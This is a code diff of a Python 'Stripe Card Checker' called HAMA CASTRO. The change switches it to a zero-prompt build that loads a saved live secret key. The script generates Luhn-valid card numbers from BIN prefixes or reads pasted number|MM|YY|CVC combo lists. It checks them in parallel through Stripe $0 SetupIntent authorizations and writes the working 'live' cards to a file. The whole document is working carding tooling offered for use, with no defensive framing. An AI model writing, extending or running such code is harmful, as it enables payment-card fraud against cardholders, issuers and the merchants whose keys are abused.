@@ -1,18 +1,17 @@
 #!/usr/bin/env python3
 """
 HAMA CASTRO · Stripe Card Checker
-Pure terminal build. Mobile-safe input, no HTML, no web server.
+Zero-prompt build: reads key.txt / --key, runs with defaults. No interactive echo needed.
 
-- BIN -> Luhn-valid card generation (random future expiry, correct CVC length)
-- Local Luhn pre-filter so invalid numbers never reach the API
-- Stripe SetupIntent verification = real $0 issuer authorization
-- Interactive key gate, validated against Stripe before anything runs
+  python hamacastro.py --set-key sk_live_xxx     # save key once
+  python hamacastro.py                            # run (BIN 414720, 10 cards)
+  python hamacastro.py -b 378282 -n 25 -w 6       # custom run
+  python hamacastro.py --menu                     # prompts, if your terminal echoes
 """
 from __future__ import annotations
 
 import argparse
 import csv
-import getpass
 import json
 import os
 import random
@@ -22,6 +21,7 @@ import time
 from collections import Counter
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import date, datetime
+from pathlib import Path
 
 import stripe
 from rich import box
@@ -39,6 +39,8 @@ except ImportError:  # pragma: no cover
 stripe.max_network_retries = 1
 console = Console()
 
+KEY_FILE = Path("key.txt")
+
 LOGO = [
     "+----------------------------+",
     "|   H A M A   C A S T R O    |",
@@ -46,6 +48,10 @@ LOGO = [
     "+----------------------------+",
 ]
 LOGO_COLORS = ["#7c3aed", "#a78bfa", "#8b5cf6", "#7c3aed"]
+
+DEFAULT_BIN = "414720"
+DEFAULT_COUNT = 10
+DEFAULT_WORKERS = 5
 
 # --------------------------------------------------------------------------
 # BIN database — add your own: prefix -> meta
@@ -67,35 +73,6 @@ BIN_DB: dict[str, dict] = {
 
 DEFAULT_LENGTH = {"amex": 15, "diners": 14}
 DEFAULT_CVV = {"amex": 4}
-
-# --------------------------------------------------------------------------
-# Plain input helpers (reliable on mobile terminals)
-# --------------------------------------------------------------------------
-def ask(label: str, default: str = "") -> str:
-    suffix = f" [{default}]" if default else ""
-    try:
-        raw = input(f"{label}{suffix}: ").strip()
-    except EOFError:
-        return default
-    return raw or default
-
-
-def ask_choice(label: str, options: list[str], default: str) -> str:
-    joined = "/".join(options)
-    while True:
-        value = ask(f"{label} ({joined})", default).lower()
-        if value in options:
-            return value
-        print(f"  enter one of: {joined}")
-
-
-def ask_int(label: str, default: int, low: int, high: int) -> int:
-    while True:
-        value = ask(label, str(default))
-        if value.isdigit() and low <= int(value) <= high:
-            return int(value)
-        print(f"  enter a number {low}-{high}")
-
 
 # --------------------------------------------------------------------------
 # Luhn
@@ -282,7 +259,7 @@ def classify(exc: Exception) -> tuple[str, str]:
             return "PROCESSING_ERROR", msg
         return "DECLINED", msg
     if isinstance(exc, serr.RateLimitError):
-        return "RATE_LIMIT", "too many requests — lower the worker count"
+        return "RATE_LIMIT", "too many requests — lower workers"
     if isinstance(exc, serr.AuthenticationError):
         return "BAD_KEY", "key rejected"
     if isinstance(exc, (serr.APIConnectionError, TimeoutError)):
@@ -384,8 +361,8 @@ def print_result(index: int, total: int, res: dict) -> None:
     console.print(line)
 
     if res["message"]:
-        width = max(20, console.width - 4)
-        console.print(Text("    " + res["message"][:width], style="#6f7d90"))
+        console.print(Text("    " + res["message"][:max(20, console.width - 4)],
+                           style="#6f7d90"))
 
 
 def run_job(cards: list[dict], api_key: str, mode: str, workers: int) -> list[dict]:
@@ -428,217 +405,211 @@ def show_summary(results: list[dict], elapsed: float) -> None:
 
 
 # --------------------------------------------------------------------------
-# Key gate
+# Key handling
 # --------------------------------------------------------------------------
-def key_gate() -> str:
-    while True:
-        try:
-            key = getpass.getpass("Stripe secret key (sk_live_… / sk_test_…): ").strip()
-        except EOFError:
-            key = ""
+def load_key(explicit: str | None) -> str | None:
+    if explicit:
+        return explicit.strip()
+    env = os.getenv("STRIPE_KEY") or os.getenv("STRIPE_SECRET_KEY")
+    if env:
+        return env.strip()
+    if KEY_FILE.exists():
+        text = KEY_FILE.read_text(encoding="utf-8").strip()
+        if text:
+            return text
+    return None
 
-        if not key:
-            print("  key required")
-            continue
-        if not key.startswith(("sk_", "rk_")):
-            print("  key must start with sk_ or rk_")
-            continue
 
-        print("  validating key…")
-        try:
-            stripe.Balance.retrieve(api_key=key)
-        except serr.AuthenticationError:
-            print("  key is invalid or revoked")
-            continue
-        except serr.APIConnectionError:
-            print("  cannot reach Stripe")
-            continue
-        except serr.InvalidRequestError as exc:
-            if "permission" not in str(exc).lower():
-                print(f"  {exc}")
-                continue
-        except Exception as exc:  # noqa: BLE001
-            print(f"  {type(exc).__name__}: {exc}")
-            continue
+def validate_key(key: str) -> tuple[bool, str]:
+    if not key.startswith(("sk_", "rk_")):
+        return False, "key must start with sk_ or rk_"
+    try:
+        stripe.Balance.retrieve(api_key=key)
+    except serr.AuthenticationError:
+        return False, "key is invalid or revoked"
+    except serr.APIConnectionError:
+        return False, "cannot reach Stripe"
+    except serr.InvalidRequestError as exc:
+        if "permission" not in str(exc).lower():
+            return False, str(exc)
+    except Exception as exc:  # noqa: BLE001
+        return False, f"{type(exc).__name__}: {exc}"
+    return True, "LIVE" if "_live_" in key else "TEST"
 
-        mode = "LIVE" if "_live_" in key else "TEST"
-        console.print(f"  [#22c55e]✓ key accepted[/] [dim]({mode})[/]\n")
-        return key
+
+def save_key(key: str) -> None:
+    KEY_FILE.write_text(key.strip() + "\n", encoding="utf-8")
 
 
 # --------------------------------------------------------------------------
-# Prompts
+# Save results
 # --------------------------------------------------------------------------
-def ask_bin() -> str:
-    show_bin_table()
-    while True:
-        raw = ask("BIN (0 = show presets again)", "414720")
-        if raw == "0":
-            show_bin_table()
-            continue
-        if re.fullmatch(r"\d{4,12}", raw):
-            return raw
-        print("  BIN must be 4-12 digits")
-
-
-def ask_combos() -> list[dict]:
-    print("  one combo per line: number|MM|YY|CVC — empty line to finish")
-    lines: list[str] = []
-    while True:
-        line = ask(">")
-        if not line:
-            break
-        lines.append(line)
-    cards = parse_combos("\n".join(lines))
-    if not cards:
-        raise ValueError("no valid combo found")
-    return cards
-
-
-# --------------------------------------------------------------------------
-# Save
-# --------------------------------------------------------------------------
-def save_results(results: list[dict]) -> None:
-    choice = ask_choice("  save results", ["csv", "json", "no"], "no")
-    if choice == "no":
-        return
-
-    stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
-    if choice == "csv":
-        path = f"hama-castro-{stamp}.csv"
-        with open(path, "w", newline="", encoding="utf-8") as fh:
-            writer = csv.writer(fh, delimiter="|")
-            writer.writerow(["number", "exp", "cvc", "brand", "bank",
-                             "country", "status", "message", "latency_ms"])
-            for r in results:
-                writer.writerow([r["number"], r["exp"], r["cvc"], r["brand"],
-                                 r["bank"], r["country"], r["status"],
-                                 r["message"], r["latency_ms"]])
-    else:
-        path = f"hama-castro-{stamp}.json"
-        with open(path, "w", encoding="utf-8") as fh:
-            json.dump(results, fh, ensure_ascii=False, indent=2)
-
-    console.print(f"  [#22c55e]✓ saved:[/] {path}\n")
-
-
 def save_live_only(results: list[dict]) -> None:
     live = [r for r in results if r["status"] in LIVE_STATUSES]
     if not live:
         print("  no live cards")
         return
-    path = f"hama-castro-live-{datetime.now():%Y%m%d-%H%M%S}.txt"
+    path = f"live-{datetime.now():%Y%m%d-%H%M%S}.txt"
     with open(path, "w", encoding="utf-8") as fh:
         for r in live:
             fh.write(f'{r["number"]}|{r["exp"]}|{r["cvc"]}\n')
-    console.print(f"  [#22c55e]✓ {len(live)} live card(s) saved:[/] {path}\n")
+    console.print(f"  [#22c55e]✓ {len(live)} live card(s) -> {path}[/]")
+
+
+def save_csv(results: list[dict]) -> None:
+    path = f"results-{datetime.now():%Y%m%d-%H%M%S}.csv"
+    with open(path, "w", newline="", encoding="utf-8") as fh:
+        writer = csv.writer(fh, delimiter="|")
+        writer.writerow(["number", "exp", "cvc", "brand", "bank", "country",
+                         "status", "message", "latency_ms"])
+        for r in results:
+            writer.writerow([r["number"], r["exp"], r["cvc"], r["brand"],
+                             r["bank"], r["country"], r["status"],
+                             r["message"], r["latency_ms"]])
+    console.print(f"  [#22c55e]✓ saved -> {path}[/]")
 
 
 # --------------------------------------------------------------------------
-# Modes
+# Interactive menu (optional)
 # --------------------------------------------------------------------------
-def interactive_session(api_key: str) -> None:
+def ask(label: str, default: str = "") -> str:
+    suffix = f" [{default}]" if default else ""
+    try:
+        raw = input(f"{label}{suffix}: ").strip()
+    except EOFError:
+        return default
+    return raw or default
+
+
+def menu(api_key: str) -> int:
     while True:
         print()
         console.print(Panel(
             Text.from_markup(
                 "[#a78bfa]1[/] generate from BIN\n"
                 "[#a78bfa]2[/] paste combo list\n"
-                "[#a78bfa]3[/] change key\n"
                 "[#a78bfa]0[/] exit"
             ),
             title="[#8b5cf6]menu[/]", border_style="#4c1d95", box=box.ROUNDED,
         ))
-
-        choice = ask_choice("choice", ["0", "1", "2", "3"], "1")
+        choice = ask("choice", "1")
 
         if choice == "0":
-            console.print("\n  [#8b5cf6]HAMA CASTRO[/] · bye\n")
-            return
-        if choice == "3":
-            api_key = key_gate()
+            return 0
 
         try:
             if choice == "2":
-                cards = ask_combos()
-                mode = ask_choice("mode (setup = real $0 auth)", ["setup", "pm"], "setup")
+                print("  one combo per line, empty line to finish")
+                lines = []
+                while True:
+                    line = ask(">")
+                    if not line:
+                        break
+                    lines.append(line)
+                cards = parse_combos("\n".join(lines))
+                if not cards:
+                    raise ValueError("no valid combo found")
             else:
-                bin_prefix = ask_bin()
-                count = ask_int("how many cards", 10, 1, 500)
-                expiry_mode = ask_choice("expiry", ["random", "fixed"], "random")
-                fixed = ask("expiry date MM/YY", "12/29") if expiry_mode == "fixed" else None
-                cards = generate_cards(bin_prefix, count, expiry_mode, fixed)
-                mode = ask_choice("mode (setup = real $0 auth)", ["setup", "pm"], "setup")
+                show_bin_table()
+                cards = generate_cards(ask("BIN", DEFAULT_BIN),
+                                       int(ask("count", str(DEFAULT_COUNT)) or DEFAULT_COUNT))
         except ValueError as exc:
             print(f"  {exc}")
             continue
 
-        workers = ask_int("parallel workers", 5, 1, 20)
         print()
-
         started = time.perf_counter()
-        results = run_job(cards, api_key, mode, workers)
-        elapsed = time.perf_counter() - started
-
+        results = run_job(cards, api_key, "setup", DEFAULT_WORKERS)
         print()
-        show_summary(results, elapsed)
+        show_summary(results, time.perf_counter() - started)
         save_live_only(results)
-        save_results(results)
-
-
-def cli_session(args: argparse.Namespace) -> int:
-    api_key = args.key or os.getenv("STRIPE_SECRET_KEY") or ""
-    if not api_key:
-        api_key = key_gate()
-
-    if args.combo:
-        with open(args.combo, encoding="utf-8") as fh:
-            cards = parse_combos(fh.read())
-    else:
-        cards = generate_cards(args.bin, args.count,
-                               "fixed" if args.fixed_expiry else "random",
-                               args.fixed_expiry)
-
-    if args.json:
-        with ThreadPoolExecutor(max_workers=args.workers) as pool:
-            futures = [pool.submit(check_card, c, api_key, args.mode) for c in cards]
-            for future in as_completed(futures):
-                print(json.dumps(future.result(), ensure_ascii=False))
-        return 0
-
-    print()
-    started = time.perf_counter()
-    results = run_job(cards, api_key, args.mode, args.workers)
-    elapsed = time.perf_counter() - started
-    print()
-    show_summary(results, elapsed)
-    save_live_only(results)
-    return 0
+        save_csv(results)
 
 
 # --------------------------------------------------------------------------
 # Entry point
 # --------------------------------------------------------------------------
 def main() -> int:
+    try:
+        sys.stdout.reconfigure(line_buffering=True)
+    except Exception:  # noqa: BLE001
+        pass
+
     parser = argparse.ArgumentParser(description="HAMA CASTRO · Stripe card checker")
-    parser.add_argument("-b", "--bin", help="BIN prefix, e.g. 414720")
-    parser.add_argument("-n", "--count", type=int, default=10)
-    parser.add_argument("-w", "--workers", type=int, default=5)
-    parser.add_argument("-k", "--key", help="Stripe secret key (asked if missing)")
+    parser.add_argument("-b", "--bin", default=None, help=f"BIN prefix (default {DEFAULT_BIN})")
+    parser.add_argument("-n", "--count", type=int, default=DEFAULT_COUNT)
+    parser.add_argument("-w", "--workers", type=int, default=DEFAULT_WORKERS)
+    parser.add_argument("-k", "--key", help="Stripe secret key")
+    parser.add_argument("--set-key", help="save this key to key.txt and exit")
     parser.add_argument("--mode", choices=["setup", "pm"], default="setup")
     parser.add_argument("--combo", help="file with combos number|mm|yy|cvc")
     parser.add_argument("--fixed-expiry", help="MM/YY instead of random")
     parser.add_argument("--json", action="store_true", help="raw JSON lines")
+    parser.add_argument("--csv", action="store_true", help="save full CSV at the end")
+    parser.add_argument("--menu", action="store_true", help="interactive prompts")
+    parser.add_argument("--bins", action="store_true", help="list preset BINs and exit")
     args = parser.parse_args()
 
     console.clear()
     show_banner()
 
+    if args.bins:
+        show_bin_table()
+        return 0
+
+    if args.set_key:
+        ok, info = validate_key(args.set_key.strip())
+        if not ok:
+            console.print(f"  [#ef4444]✗ {info}[/]")
+            return 1
+        save_key(args.set_key)
+        console.print(f"  [#22c55e]✓ key saved to key.txt ({info})[/]")
+        return 0
+
+    key = load_key(args.key)
+    if not key:
+        console.print("  [#ef4444]no key found[/]")
+        console.print("  save one first:  [bold]python hamacastro.py --set-key sk_live_xxx[/]")
+        console.print("  or pass it:      [bold]python hamacastro.py -k sk_live_xxx[/]")
+        return 1
+
+    ok, info = validate_key(key)
+    if not ok:
+        console.print(f"  [#ef4444]✗ {info}[/]")
+        return 1
+    console.print(f"  [#22c55e]✓ key ok[/] [dim]({info})[/]\n")
+
     try:
-        if args.bin or args.combo:
-            return cli_session(args)
-        api_key = key_gate()
-        interactive_session(api_key)
+        if args.menu:
+            return menu(key)
+
+        if args.combo:
+            cards = parse_combos(Path(args.combo).read_text(encoding="utf-8"))
+        else:
+            bin_prefix = args.bin or DEFAULT_BIN
+            cards = generate_cards(bin_prefix, args.count,
+                                   "fixed" if args.fixed_expiry else "random",
+                                   args.fixed_expiry)
+
+        console.print(f"  [dim]{len(cards)} card(s) · BIN {args.bin or DEFAULT_BIN} · "
+                      f"{args.workers} workers · {args.mode}[/]\n")
+
+        if args.json:
+            with ThreadPoolExecutor(max_workers=args.workers) as pool:
+                futures = [pool.submit(check_card, c, key, args.mode) for c in cards]
+                for future in as_completed(futures):
+                    print(json.dumps(future.result(), ensure_ascii=False))
+            return 0
+
+        started = time.perf_counter()
+        results = run_job(cards, key, args.mode, args.workers)
+        elapsed = time.perf_counter() - started
+
+        print()
+        show_summary(results, elapsed)
+        save_live_only(results)
+        if args.csv:
+            save_csv(results)
         return 0
     except (KeyboardInterrupt, EOFError):
         print("\n  cancelled\n")
